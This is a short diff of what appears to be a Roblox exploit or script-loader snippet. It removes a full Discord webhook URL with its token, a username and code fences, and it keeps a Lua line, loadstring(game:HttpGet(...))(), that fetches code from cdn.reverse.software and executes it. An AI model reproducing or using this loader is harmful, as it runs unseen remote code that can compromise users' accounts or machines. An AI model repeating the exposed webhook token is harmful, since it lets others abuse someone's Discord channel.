@@ -1,5 +1,2 @@
-``https://discord.com/api/webhooks/1395265719611949127/LRRW_yNA_ICuH7xPJwQsy8ktqDklAYw5IFdHTk_9VBE1Eib2ofIW4sVsuaDt0r83laqr``
- ``mark_43126``
-```lua
 ID="fdc50673-f726-490b-b42b-26a2d99ebe5b";
-loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()```
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
